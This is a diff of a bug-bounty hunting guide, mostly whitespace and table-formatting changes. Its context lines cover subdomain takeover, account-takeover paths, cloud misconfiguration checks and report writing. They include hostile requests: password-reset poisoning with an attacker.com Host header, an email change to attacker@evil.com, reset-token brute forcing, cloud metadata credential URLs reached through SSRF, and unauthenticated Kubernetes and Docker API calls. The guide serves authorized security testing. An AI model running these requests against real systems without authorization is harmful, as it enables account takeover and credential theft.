 ```
 "There isn't a GitHub Pages site here"  -> GitHub Pages
 "NoSuchBucket"                          -> AWS S3
@@ -1185,14 +1263,16 @@ nuclei -l /tmp/subs.txt -t ~/nuclei-templates/takeovers/ -o /tmp/takeovers.txt
 ```
 
 ### Impact Escalation
+
 - Basic takeover: serve page under target.com subdomain -> Low/Medium
-- + Cookies: if target.com sets cookie with domain=.target.com -> credential theft -> High
-- + OAuth redirect: if sub.target.com is a registered redirect_uri -> ATO chain -> Critical
-- + CSP bypass: if sub.target.com is in target's CSP -> XSS anywhere -> Critical
+- - Cookies: if target.com sets cookie with domain=.target.com -> credential theft -> High
+- - OAuth redirect: if sub.target.com is a registered redirect_uri -> ATO chain -> Critical
+- - CSP bypass: if sub.target.com is in target's CSP -> XSS anywhere -> Critical
 
 ## ATO -- Account Takeover (Complete Taxonomy)
 
 ### Path 1: Password Reset Poisoning (Host Header Injection)
+
 ```bash
 POST /forgot-password
 Host: attacker.com
@@ -1203,18 +1283,22 @@ email=victim@company.com
 ```
 
 ### Path 2: Reset Token in Referrer Leak
+
 After clicking reset link, if page loads external resources -> token in Referer header to external domain.
 
 ### Path 3: Predictable / Weak Reset Tokens
+
 ```bash
 # If token < 16 hex chars or numeric only -> brute-forceable
 ffuf -u "https://target.com/reset?token=FUZZ" -w <(seq -w 000000 999999) -fc 404 -t 50
 ```
 
 ### Path 4: Token Not Expiring / Reuse
+
 Request token -> wait 2 hours -> use it -> still works? Request token #1 -> request token #2 -> use token #1 -> still works?
 
 ### Path 5: Email Change Without Re-Authentication
+
 ```bash
 PUT /api/user/email
 {"new_email": "attacker@evil.com"}
@@ -1222,14 +1306,17 @@ PUT /api/user/email
 ```
 
 ### Path 6: OAuth Account Linking Abuse
+
 Can you link an OAuth account from a different email to an existing account?
 
 ### Path 7: Session Fixation
+
 GET /login -> note Set-Cookie session=XYZ -> Log in -> does session ID change? If not = fixation.
 
 ## Cloud / Infra Misconfigs
 
 ### S3 / GCS / Azure Blob
+
 ```bash
 # S3 public listing
 aws s3 ls s3://target-bucket-name --no-sign-request
@@ -1241,6 +1328,7 @@ done
 ```
 
 ### EC2 Metadata (via SSRF)
+
 ```bash
 http://169.254.169.254/latest/meta-data/iam/security-credentials/
 # Returns role name, then:
@@ -1255,6 +1343,7 @@ http://169.254.169.254/metadata/instance?api-version=2021-02-01
 ```
 
 ### Firebase Open Rules
+
 ```bash
 curl -s "https://TARGET-APP.firebaseio.com/.json"
 # If data returned -> open read
@@ -1263,6 +1352,7 @@ curl -s -X PUT "https://TARGET-APP.firebaseio.com/test.json" -d '"pwned"'
 ```
 
 ### Exposed Admin Panels
+
 ```bash
 /jenkins       /grafana       /kibana        /elasticsearch
 /swagger-ui.html  /api-docs   /phpMyAdmin    /adminer.php
@@ -1270,6 +1360,7 @@ curl -s -X PUT "https://TARGET-APP.firebaseio.com/test.json" -d '"pwned"'
 ```
 
 ### Kubernetes / Docker
+
 ```bash
 # K8s API (unauthenticated):
 curl -sk https://TARGET:6443/api/v1/namespaces/default/pods
@@ -1286,29 +1377,37 @@ curl -s http://TARGET:2375/containers/json
 All 7 must be YES. Any NO -> STOP.
 
 ### Q1: Can I exploit this RIGHT NOW with a real PoC?
+
 Write the exact HTTP request. If you cannot produce a working request -> KILL IT.
 
 ### Q2: Does it affect a REAL user who took NO unusual actions?
+
 No "the user would need to..." with 5 preconditions. Victim did nothing special.
 
 ### Q3: Is the impact concrete (money, PII, ATO, RCE)?
+
 "Technically possible" is not impact. "I read victim's SSN" is impact.
 
 ### Q4: Is this in scope per the program policy?
+
 Check the exact domain/endpoint against the program's scope page.
 
 ### Q5: Did I check Hacktivity/changelog for duplicates?
+
 Search the program's disclosed reports and recent changelog entries.
 
 ### Q6: Is this NOT on the "always rejected" list?
+
 Check the list below. If it's there and you can't chain it -> KILL IT.
 
 ### Q7: Would a triager reading this say "yes, that's a real bug"?
+
 Read your report as if you're a tired triager at 5pm on a Friday. Does it pass?
 
 ## 4 Pre-Submission Gates
 
 ### Gate 0: Reality Check (30 seconds)
+
 ```
 [ ] The bug is real -- confirmed with actual HTTP requests, not just code reading
 [ ] The bug is in scope -- checked program scope explicitly
@@ -1317,6 +1416,7 @@ Read your report as if you're a tired triager at 5pm on a Friday. Does it pass?
 ```
 
 ### Gate 1: Impact Validation (2 minutes)
+
 ```
 [ ] I can answer: "What can an attacker DO that they couldn't before?"
 [ ] The answer is more than "see non-sensitive data"
@@ -1325,6 +1425,7 @@ Read your report as if you're a tired triager at 5pm on a Friday. Does it pass?
 ```
 
 ### Gate 2: Deduplication Check (5 minutes)
+
 ```
 [ ] Searched HackerOne Hacktivity for this program + similar bug title
 [ ] Searched GitHub issues for target repo
@@ -1333,6 +1434,7 @@ Read your report as if you're a tired triager at 5pm on a Friday. Does it pass?
 ```
 
 ### Gate 3: Report Quality (10 minutes)
+
 ```
 [ ] Title: One sentence, contains vuln class + location + impact
 [ ] Steps to reproduce: Copy-pasteable HTTP request
@@ -1344,7 +1446,7 @@ Read your report as if you're a tired triager at 5pm on a Friday. Does it pass?
 ## CVSS 3.1 Quick Guide
 
 | Factor | Low (0-3.9) | Medium (4-6.9) | High (7-8.9) | Critical (9-10) |
-|--------|-------------|----------------|--------------|-----------------|
+| -------- | ------------- | ---------------- | -------------- | ----------------- |
 | Attack Vector | Physical | Local | Adjacent | Network |
 | Privileges | High | Low | None | None |
 | User Interaction | Required | Required | None | None |
@@ -1353,7 +1455,7 @@ Read your report as if you're a tired triager at 5pm on a Friday. Does it pass?
 ### Typical Scores by Bug Class
 
 | Bug | Typical CVSS | Severity |
-|----|------|---------|
+| ---- | ------ | --------- |
 | IDOR (read PII) | 6.5 | Medium |
 | IDOR (write/delete) | 7.5 | High |
 | Auth bypass -> admin | 9.8 | Critical |
@@ -1377,7 +1479,7 @@ Missing CSP/HSTS/security headers, missing SPF/DKIM/DMARC, GraphQL introspection
 These low findings become valid bugs when chained:
 
 | Low Finding | + Chain | = Valid Bug |
-|------------|---------|-------------|
+| ------------ | --------- | ------------- |
 | Open redirect | + OAuth code theft | ATO |
 | Clickjacking | + sensitive action + PoC | Account action |
 | CORS wildcard | + credentialed exfil | Data theft |
@@ -1443,6 +1545,7 @@ Fix Suggestion:
 ```
 
 ## Human Tone Rules (Avoid AI-Sounding Writing)
+
 - Start sentences with the impact, not the vulnerability name
 - Write like you're explaining to a smart developer, not a textbook
 - Use "I" and active voice: "I found that..." not "A vulnerability was discovered..."
@@ -1456,6 +1559,7 @@ Fix Suggestion:
 ```
 
 **Good titles:**
+
 ```
 IDOR in /api/v2/invoices/{id} allows authenticated user to read any customer's invoice data
 Missing auth on POST /api/admin/users allows unauthenticated attacker to create admin accounts
@@ -1465,6 +1569,7 @@ Race condition in coupon redemption allows same code to be used unlimited times
 ```
 
 **Bad titles:**
+
 ```
 IDOR vulnerability found
 Broken access control
@@ -1499,7 +1604,7 @@ This requires [prerequisites] and leaves [detection/reversibility].
 When payout is being downgraded, use these counters:
 
 | Program Says | You Counter With |
-|---|---|
+| --- | --- |
 | "Requires authentication" | "Attacker needs only a free account (no special role)" |
 | "Limited impact" | "Affects [N] users / [PII type] / [$ amount]" |
 | "Already known" | "Show me the report number -- I searched and found none" |
@@ -1511,11 +1616,13 @@ When payout is being downgraded, use these counters:
 # RESOURCES
 
 ## Bug Bounty Platforms
+
 - [HackerOne Hacktivity](https://hackerone.com/hacktivity) -- Disclosed reports
 - [Bugcrowd Crowdstream](https://bugcrowd.com/crowdstream) -- Public findings
 - [Intigriti Leaderboard](https://www.intigriti.com/researcher/leaderboard)
 
 ## Learning
+
 - [PortSwigger Web Academy](https://portswigger.net/web-security) -- Free vuln labs (best)
 - [HackTricks](https://book.hacktricks.xyz) -- Attack technique reference
 - [PayloadsAllTheThings](https://github.com/swisskyrepo/PayloadsAllTheThings) -- Payload reference
@@ -1523,11 +1630,13 @@ When payout is being downgraded, use these counters:
 - [ProjectDiscovery Chaos](https://chaos.projectdiscovery.io) -- Free subdomain datasets
 
 ## Wordlists
+
 - [SecLists](https://github.com/danielmiessler/SecLists) -- Comprehensive wordlists
 - [HowToHunt](https://github.com/KathanP19/HowToHunt) -- Step-by-step vuln hunting
 - [DefaultCreds](https://github.com/ihebski/DefaultCreds-cheat-sheet) -- Default credentials
 
 ## Payload Databases
+
 - [XSSHunter](https://xsshunter.trufflesecurity.com/) -- Blind XSS detection
 - [interactsh](https://app.interactsh.com) -- OOB callback server
 
